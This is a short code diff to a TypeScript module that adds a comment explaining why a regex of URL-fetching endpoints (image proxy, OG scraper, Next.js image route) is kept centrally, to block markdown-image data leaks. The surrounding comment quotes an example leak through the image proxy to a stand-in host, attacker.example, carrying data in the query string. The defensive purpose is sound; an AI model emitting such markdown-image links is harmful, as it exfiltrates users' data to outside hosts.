@@ -81,6 +81,10 @@ export function resolveAppOriginUrl(url: string, origins: AppOrigins = readAppOr
  * reaches the URL they are given, so `![](/api/image-proxy?url=https://attacker.example/?d=…)` leaks as a third-party
  * image does. Matched at any segment boundary, so a prefix in front of them (a tenant's `/content/` proxy to the hub)
  * matches too.
+ *
+ * The list lives here, not with each host, because the host that renders the markdown is not always the one that owns
+ * the fetcher: OpenFrame renders it and reaches the hub's under `/content/`. A new hub route that fetches a URL from its
+ * query string is added here.
  */
 const URL_FETCHER_PATH_RE =
   /(?:^|\/)(?:api\/image-proxy|api\/(?:blog\/)?og-scraper|api\/og-placeholder|api\/video-poster|_next\/image)(?:\/|$)/i;
